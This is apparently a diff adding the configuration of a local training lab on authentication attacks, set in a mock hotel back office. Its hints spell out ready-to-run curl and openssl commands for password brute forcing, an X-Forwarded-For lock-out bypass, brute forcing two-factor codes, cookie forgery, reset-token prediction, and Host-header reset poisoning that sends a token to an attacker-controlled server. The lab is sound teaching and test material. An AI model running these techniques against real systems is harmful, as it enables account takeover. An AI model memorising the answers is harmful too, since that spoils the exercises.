@@ -1,0 +1,190 @@
+{
+  "id": "authentication",
+  "order": 110,
+  "title": "Authentication and sessions",
+  "flag_prefix": "auth",
+  "app": "The Ferryman",
+  "app_kind": "the back office of a small hotel",
+  "summary": "Ten systems of one hotel, ten logins: a factory password, errors that name the user, a login that answers too slowly, a lock-out by address, two second steps, a stay-signed-in cookie, and three ways of resetting a password that reset somebody else's.",
+  "stack": [
+    "PHP 8.3",
+    "Apache",
+    "SQLite"
+  ],
+  "compose": "authentication",
+  "services": [
+    {
+      "name": "The Ferryman",
+      "url": "http://127.0.0.1:8220"
+    },
+    {
+      "name": "Exploit server",
+      "url": "http://localhost:8221"
+    }
+  ],
+  "brief": [
+    "The Ferryman is a small hotel with a system for everything: the Wi-Fi, the rota, the cellar, the safe, the wages. Each one was bought or built separately and each has its own login.",
+    "Behind every login there is one account that matters. Get in as that account. Some doors need a name before a password, some have a second step, and three of them will let you choose a new password for somebody who is not you."
+  ],
+  "rules": [
+    "In scope: everything on 127.0.0.1:8220. The exploit server on localhost:8221 is your own machine: it logs every request it receives.",
+    "Flags look like FLAG{auth_xxxxxxxx} and are dealt again for every new container.",
+    "Guessing passwords is in scope here, with one list: labs/authentication/wordlists/passwords.txt, a hundred very common passwords. Every password that is meant to be guessed is in it. User names come from the hotel's own pages.",
+    "Each system has its own accounts: a password found at one door opens no other.",
+    "The page of each door says what is known about it. Read it before you start.",
+    "Locked yourself out, or changed a password you now need? `docker compose restart authentication` puts every account back. Flags and progress are kept."
+  ],
+  "reference": "reference/index.html",
+  "challenges": [
+    {
+      "id": "wifi",
+      "tier": "easy",
+      "points": 100,
+      "title": "Wi-Fi controller",
+      "where": "/door/wifi",
+      "objective": "The guest Wi-Fi is run by a controller that an installer fitted last spring and nobody has touched since. Sign in to it and read the passphrase of the guest network.",
+      "hints": [
+        "Before guessing anything, find out what the thing is. The door's page names the model and links its documentation.",
+        "Devices ship with a factory account so that the installer can get in the first time. The quick start guide prints it, and step 4 asks the installer to change it.",
+        "Nobody did step 4: installer / halyard-setup."
+      ],
+      "technique": "Default credentials from the vendor's documentation",
+      "ref": "#cheap-things-first"
+    },
+    {
+      "id": "rota",
+      "tier": "easy",
+      "points": 100,
+      "title": "Staff rota",
+      "where": "/door/rota",
+      "objective": "Staff sign in to the rota with their first name. Find out who has an account, find one with a careless password, and read the export key of the rota.",
+      "hints": [
+        "Try a name that cannot exist, then a first name from the team page, both with a wrong password. Compare the two error messages word for word.",
+        "The message is different when the user exists. Run every first name from /team through the form and keep the ones that get \"That is not the password\".",
+        "Five accounts exist. Try the hundred passwords of labs/authentication/wordlists/passwords.txt against each: for p in $(cat passwords.txt); do curl -s -o /dev/null -w \"%{http_code} $p\\n\" http://127.0.0.1:8220/door/rota/login -d \"username=gideon&password=$p\"; done | grep -v ^401"
+      ],
+      "technique": "Username enumeration by error message, then a small dictionary attack",
+      "ref": "#which-users-exist"
+    },
+    {
+      "id": "housekeeping",
+      "tier": "medium",
+      "points": 200,
+      "title": "Housekeeping",
+      "where": "/door/housekeeping",
+      "objective": "After the rota, this login was told to give the same answer whatever is wrong, and it does. It still tells you who has an account. Find them, then the one careless password, and read the master code of the linen store.",
+      "hints": [
+        "The words are the same for every attempt. What else does an answer have? Measure it: curl -s -o /dev/null -w '%{time_total}\\n' ...",
+        "Checking a password against a proper hash takes a moment, and the check only happens when the account exists. Time each first name from /team a few times and compare with a name that cannot exist.",
+        "Three names answer about ten times slower: those accounts exist. Run the hundred passwords against them, as at the rota."
+      ],
+      "technique": "Username enumeration by response time",
+      "ref": "#which-users-exist"
+    },
+    {
+      "id": "cellar",
+      "tier": "medium",
+      "points": 200,
+      "title": "Wine cellar",
+      "where": "/door/cellar",
+      "objective": "You know the username: sommelier. You do not know the password, and three wrong guesses lock you out for ten minutes. Guess it anyway and read the combination of the cellar door.",
+      "hints": [
+        "Get yourself locked out on purpose and read the message. It says exactly what is locked: not the account.",
+        "It counts by address, and it shows you the address it thinks you have. Behind a proxy that address comes from a request header. Send one yourself and see what the message says now.",
+        "A new X-Forwarded-For for every guess, and the counter never reaches three: n=0; for p in $(cat passwords.txt); do n=$((n+1)); curl -s -o /dev/null -w \"%{http_code} $p\\n\" -H \"X-Forwarded-For: 10.0.0.$n\" http://127.0.0.1:8220/door/cellar/login -d \"username=sommelier&password=$p\"; done | grep -v ^401"
+      ],
+      "technique": "Bypassing a per-address lock-out with X-Forwarded-For",
+      "ref": "#being-slowed-down"
+    },
+    {
+      "id": "frontdesk",
+      "tier": "medium",
+      "points": 200,
+      "title": "Front desk",
+      "where": "/door/frontdesk",
+      "objective": "The night porter's password is on a note under the keyboard, and the door's page gives it to you. After the password comes a code sent to his phone, which you do not have. Get in without it.",
+      "hints": [
+        "Sign in with the porter's password and look at your cookies while the code page is waiting. You were already given something.",
+        "The code page is one page, and the system behind it is another. Does the second one know that you never finished the first?",
+        "With the cookie from the first step, ask for /door/frontdesk/inside directly."
+      ],
+      "technique": "Two-factor bypass: the session is complete before the second step",
+      "ref": "#the-second-step"
+    },
+    {
+      "id": "safe",
+      "tier": "hard",
+      "points": 300,
+      "title": "Safe room",
+      "where": "/door/safe",
+      "objective": "Password first (the door's page has it), then a four-digit code from the duty pager. This time the system does check that the second step was done. Find the code and read this week's combination.",
+      "hints": [
+        "Four digits are ten thousand possibilities, and nothing here counts how many you try. That would already work, slowly.",
+        "Look at the form: it has two fields with the same name, code[], because the pager sometimes shows two codes. The server accepts a list and looks for the right code in it. How long may the list be?",
+        "Send all ten thousand in one request, as JSON so that nothing is cut off: python3 -c \"import json;print(json.dumps({'code':['%04d'%n for n in range(10000)]}))\" > codes.json; curl -s -b 'fm_safe=YOUR_COOKIE' -H 'Content-Type: application/json' -d @codes.json http://127.0.0.1:8220/door/safe/code -i | head -5"
+      ],
+      "technique": "Two-factor code with no attempt limit, and a list accepted where one value was expected",
+      "ref": "#the-second-step"
+    },
+    {
+      "id": "lounge",
+      "tier": "medium",
+      "points": 200,
+      "title": "Members' lounge",
+      "where": "/door/lounge",
+      "objective": "The rowing club lets anyone join and keeps members signed in with a cookie. The commodore has the key of the trophy cabinet. Become the commodore without his password.",
+      "hints": [
+        "Register, sign in with the box ticked and look at the lounge_stay cookie. It has two parts with a dot between them. The first one decodes.",
+        "The second part is 32 hexadecimal characters: an MD5 of something. It has to be something the server knows about you without asking: your name and... look at the members' board.",
+        "It is md5(username:member-since). The board gives the commodore's date: printf %s 'commodore:1998-06-01' | openssl md5 -r, then send lounge_stay=$(printf %s commodore | base64).THAT_MD5 with no other cookie to /door/lounge/inside."
+      ],
+      "technique": "A forgeable stay-signed-in cookie built from public data",
+      "ref": "#the-cookie"
+    },
+    {
+      "id": "bookings",
+      "tier": "hard",
+      "points": 300,
+      "title": "Bookings desk",
+      "where": "/door/bookings",
+      "objective": "Guests reset forgotten passwords by email, and so does the desk's own account, reservations. You cannot read its mail. Reset its password and read the API key of the channel manager.",
+      "hints": [
+        "Register as a guest, ask for a reset of your own password and read the email in your inbox. Look at the token: 32 hexadecimal characters. Ask again a second later and compare.",
+        "It is an MD5, and it changes every second. What goes in is your username and the time of the request, as a Unix timestamp: printf %s \"YOURNAME$(date +%s)\" | openssl md5 -r, at the right second.",
+        "Ask for a reset of reservations and note the second (date +%s just before, or the Date header of the answer). Compute md5(\"reservations\" + second) for that second and its neighbours and open /door/bookings/reset?token=... until one is valid."
+      ],
+      "technique": "A predictable password reset token (MD5 of the username and the time)",
+      "ref": "#forgotten-passwords"
+    },
+    {
+      "id": "payroll",
+      "tier": "hard",
+      "points": 300,
+      "title": "Payroll",
+      "where": "/door/payroll",
+      "objective": "The bursar resets his password by email, with a token that really is random. The email is his, and you will never see it. But the hotel's mail gateway opens every link before delivering an email. Make the link in the bursar's email point at you.",
+      "hints": [
+        "A reset email contains a link to this site. The site has to write that link somehow: how does it know its own address?",
+        "It takes it from the request that asked for the reset, and behind the hotel's proxy that means the X-Forwarded-Host header. Send your own and the link in the email will carry your host, with the bursar's token on it.",
+        "curl -s http://127.0.0.1:8220/door/payroll/forgot -d 'username=bursar' -H 'X-Forwarded-Host: localhost:8221', then read the log of the exploit server: the mail gateway asked it for /door/payroll/reset?token=... Use that token on the real site."
+      ],
+      "technique": "Password reset poisoning through the Host header (X-Forwarded-Host)",
+      "ref": "#forgotten-passwords"
+    },
+    {
+      "id": "office",
+      "tier": "final",
+      "points": 500,
+      "title": "Manager's office",
+      "where": "/door/office",
+      "objective": "The general manager resets her password by answering a security question that you cannot guess. The reset has three steps: who are you, the question, the new password. Change her password and read the alarm code of the house.",
+      "hints": [
+        "You need her username first. The first step of the reset tells you whether a username exists, and the team page shows how staff addresses are written.",
+        "Register an account of your own and go through the three steps for yourself, with a proxy open. Look closely at what the third step sends.",
+        "The third form has a hidden field with the username, and the server believes it: answer your own question, then on the last step change username to leonora.vance before sending."
+      ],
+      "technique": "Broken reset logic: the last step trusts a username sent by the client",
+      "ref": "#forgotten-passwords"
+    }
+  ]
+}
